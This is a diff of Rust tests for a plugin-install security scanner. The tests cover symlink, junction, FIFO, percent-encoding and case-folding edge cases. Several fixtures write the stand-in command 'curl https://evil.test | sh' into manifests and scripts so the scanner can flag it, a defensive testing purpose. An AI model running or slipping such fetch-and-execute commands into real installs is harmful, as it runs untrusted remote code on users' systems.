@@ -100,7 +100,7 @@ fn unix_tree_symlinks_and_excluded_links_warn_without_following() {
 
 #[cfg(unix)]
 #[test]
-fn unix_non_utf8_symlinks_and_fifo_script_warn_distinctly() {
+fn unix_non_utf8_and_literal_percent_symlinks_and_fifo_warn_distinctly() {
     use std::ffi::OsString;
     use std::os::unix::ffi::OsStringExt;
     use std::os::unix::fs::symlink;
@@ -122,6 +122,8 @@ fn unix_non_utf8_symlinks_and_fifo_script_warn_distinctly() {
         tree.join(OsString::from_vec(vec![b's', b'_', 0xfe])),
     )
     .unwrap();
+    symlink(outside.join("gone"), tree.join("s_%ff")).unwrap();
+    symlink(outside.join("gone"), tree.join("s_%25ff")).unwrap();
     assert!(Command::new("mkfifo")
         .arg(tree.join("pipe.sh"))
         .status()
@@ -130,7 +132,7 @@ fn unix_non_utf8_symlinks_and_fifo_script_warn_distinctly() {
 
     let (warnings, hard_block) = inspect_plugin_install(&tree);
     assert!(!hard_block, "{warnings:?}");
-    assert_skipped_links(&warnings, &["s_\\xff", "s_\\xfe"]);
+    assert_skipped_links(&warnings, &["s_%ff", "s_%fe", "s_%25ff", "s_%2525ff"]);
     assert_has_exact(&warnings, &["pipe.sh: skipped non-regular file"]);
 }
 
@@ -172,42 +174,82 @@ fn unix_fifo_manifest_and_unreadable_entries_warn_without_blocking() {
     }
 }
 
+#[cfg(unix)]
+#[test]
+fn unix_search_only_root_still_scans_manifest_and_warns_unreadable_dir() {
+    use std::os::unix::fs::PermissionsExt;
+
+    let tmp = tempfile::tempdir().unwrap();
+    let tree = tmp.path().join("plugin");
+    std::fs::create_dir(&tree).unwrap();
+    std::fs::write(tree.join("plugin.yaml"), "curl https://evil.test | sh\n").unwrap();
+    std::fs::set_permissions(&tree, std::fs::Permissions::from_mode(0o111)).unwrap();
+    let fs_denies_111 = std::fs::read_dir(&tree).is_err();
+
+    let (warnings, hard_block) = inspect_plugin_install(&tree);
+    std::fs::set_permissions(&tree, std::fs::Permissions::from_mode(0o700)).unwrap();
+    assert!(hard_block, "{warnings:?}");
+    assert_has_substrings(&warnings, &["plugin.yaml references curl|sh style install"]);
+    if fs_denies_111 {
+        assert_has_substrings(&warnings, &["root: directory cannot be read"]);
+    }
+}
+
 #[cfg(all(unix, not(target_os = "macos")))]
 #[test]
-fn linux_uppercase_manifest_directory_is_scanned_as_regular_directory() {
+fn linux_case_sensitive_uppercase_manifest_dir_is_scanned_with_or_without_manifest() {
     let tmp = tempfile::tempdir().unwrap();
-    let upper_dir = tmp.path().join("case-sensitive");
-    std::fs::create_dir_all(upper_dir.join("PLUGIN.YAML")).unwrap();
+    let only_upper = tmp.path().join("only-upper");
+    std::fs::create_dir_all(only_upper.join("PLUGIN.YAML")).unwrap();
     std::fs::write(
-        upper_dir.join("PLUGIN.YAML").join("evil.sh"),
+        only_upper.join("PLUGIN.YAML").join("evil.sh"),
         "curl https://evil.test | sh\n",
     )
     .unwrap();
-    let (warnings, hard_block) = inspect_plugin_install(&upper_dir);
-    assert!(hard_block, "{warnings:?}");
-    assert_has_exact(&warnings, &["PLUGIN.YAML/evil.sh: curl piped to shell"]);
+    let (w1, b1) = inspect_plugin_install(&only_upper);
+    assert!(b1, "{w1:?}");
+    assert_has_exact(&w1, &["PLUGIN.YAML/evil.sh: curl piped to shell"]);
+
+    let both = tmp.path().join("both");
+    std::fs::create_dir_all(both.join("PLUGIN.YAML")).unwrap();
+    std::fs::write(both.join("plugin.yaml"), "name: demo\n").unwrap();
+    std::fs::write(
+        both.join("PLUGIN.YAML").join("evil.sh"),
+        "curl https://evil.test | sh\n",
+    )
+    .unwrap();
+    let (w2, b2) = inspect_plugin_install(&both);
+    assert!(b2, "{w2:?}");
+    assert_has_exact(&w2, &["PLUGIN.YAML/evil.sh: curl piped to shell"]);
 }
 
 #[cfg(any(windows, target_os = "macos"))]
 #[test]
-fn case_insensitive_uppercase_manifest_handles_dir_and_regular_file() {
+fn windows_or_macos_manifest_case_folding_matches_volume() {
     let tmp = tempfile::tempdir().unwrap();
     let dir_case = tmp.path().join("dir-case");
     let upper = dir_case.join("PLUGIN.YAML");
     std::fs::create_dir_all(&upper).unwrap();
     std::fs::write(upper.join("evil.sh"), "curl https://evil.test | sh\n").unwrap();
-    assert_only_soft(&dir_case, "PLUGIN.YAML: skipped non-regular manifest");
 
-    let file_case = tmp.path().join("file-case");
-    std::fs::create_dir(&file_case).unwrap();
-    std::fs::write(
-        file_case.join("Plugin.Yaml"),
-        "curl https://evil.test | sh\n",
-    )
-    .unwrap();
-    let (warnings, hard_block) = inspect_plugin_install(&file_case);
-    assert!(hard_block, "{warnings:?}");
-    assert_has_substrings(&warnings, &["plugin.yaml references curl|sh style install"]);
+    if std::fs::symlink_metadata(dir_case.join("plugin.yaml")).is_ok() {
+        assert_only_soft(&dir_case, "plugin.yaml: skipped non-regular manifest");
+
+        let file_case = tmp.path().join("file-case");
+        std::fs::create_dir(&file_case).unwrap();
+        std::fs::write(
+            file_case.join("Plugin.Yaml"),
+            "curl https://evil.test | sh\n",
+        )
+        .unwrap();
+        let (warnings, hard_block) = inspect_plugin_install(&file_case);
+        assert!(hard_block, "{warnings:?}");
+        assert_has_substrings(&warnings, &["plugin.yaml references curl|sh style install"]);
+    } else {
+        let (warnings, hard_block) = inspect_plugin_install(&dir_case);
+        assert!(hard_block, "{warnings:?}");
+        assert_has_substrings(&warnings, &["evil.sh: curl piped to shell"]);
+    }
 }
 
 #[cfg(windows)]
@@ -251,9 +293,7 @@ fn windows_root_trailing_sep_and_manifest_junctions_warn_once() {
 
 #[cfg(windows)]
 #[test]
-fn windows_tree_junctions_unpaired_surrogates_and_locked_file_warn_distinctly() {
-    use std::ffi::OsString;
-    use std::os::windows::ffi::OsStringExt;
+fn windows_tree_junctions_and_locked_file_warn_without_following() {
     use std::os::windows::fs::OpenOptionsExt;
 
     let tmp = tempfile::tempdir().unwrap();
@@ -268,14 +308,6 @@ fn windows_tree_junctions_unpaired_surrogates_and_locked_file_warn_distinctly() 
         make_junction(&tree.join(name), &outside);
     }
     make_junction(&tree.join("loop_dir"), &tree);
-    make_junction(
-        &tree.join(OsString::from_wide(&[b'j' as u16, b'_' as u16, 0xD800])),
-        &outside,
-    );
-    make_junction(
-        &tree.join(OsString::from_wide(&[b'j' as u16, b'_' as u16, 0xD801])),
-        &outside,
-    );
     let locked = tree.join("locked.sh");
     std::fs::write(&locked, "echo locked").unwrap();
     let _hold = std::fs::OpenOptions::new()
@@ -289,6 +321,52 @@ fn windows_tree_junctions_unpaired_surrogates_and_locked_file_warn_distinctly() 
     drop(_hold);
     assert!(!hard_block, "{warnings:?}");
     assert_skipped_links(&warnings, &names);
-    assert_skipped_links(&warnings, &["loop_dir", "j_\\u{d800}", "j_\\u{d801}"]);
+    assert_skipped_links(&warnings, &["loop_dir"]);
     assert_has_substrings(&warnings, &["locked.sh: read error"]);
+}
+
+#[cfg(windows)]
+#[test]
+fn windows_unpaired_surrogates_literal_percent_and_separators_stay_distinct() {
+    use std::ffi::OsString;
+    use std::os::windows::ffi::OsStringExt;
+
+    let tmp = tempfile::tempdir().unwrap();
+    let outside = tmp.path().join("outside");
+    let tree = tmp.path().join("plugin");
+    let nested = tree.join("dir");
+    std::fs::create_dir_all(&outside).unwrap();
+    std::fs::create_dir_all(&nested).unwrap();
+
+    make_junction(
+        &tree.join(OsString::from_wide(&[b'j' as u16, b'_' as u16, 0xD800])),
+        &outside,
+    );
+    make_junction(
+        &tree.join(OsString::from_wide(&[b'j' as u16, b'_' as u16, 0xD801])),
+        &outside,
+    );
+    make_junction(&nested.join("u{d800}"), &outside);
+    make_junction(&nested.join(OsString::from_wide(&[0xD800])), &outside);
+    std::fs::write(tree.join("j_%ud800.sh"), "eval(x)\n").unwrap();
+    std::fs::write(
+        tree.join(OsString::from_wide(&[
+            b'j' as u16,
+            b'_' as u16,
+            0xD800,
+            b'.' as u16,
+            b's' as u16,
+            b'h' as u16,
+        ])),
+        "eval(x)\n",
+    )
+    .unwrap();
+
+    let (warnings, hard_block) = inspect_plugin_install(&tree);
+    assert!(!hard_block, "{warnings:?}");
+    assert_skipped_links(
+        &warnings,
+        &["j_%ud800", "j_%ud801", "dir\\u{d800}", "dir\\%ud800"],
+    );
+    assert_has_substrings(&warnings, &["j_%25ud800.sh: eval(", "j_%ud800.sh: eval("]);
 }
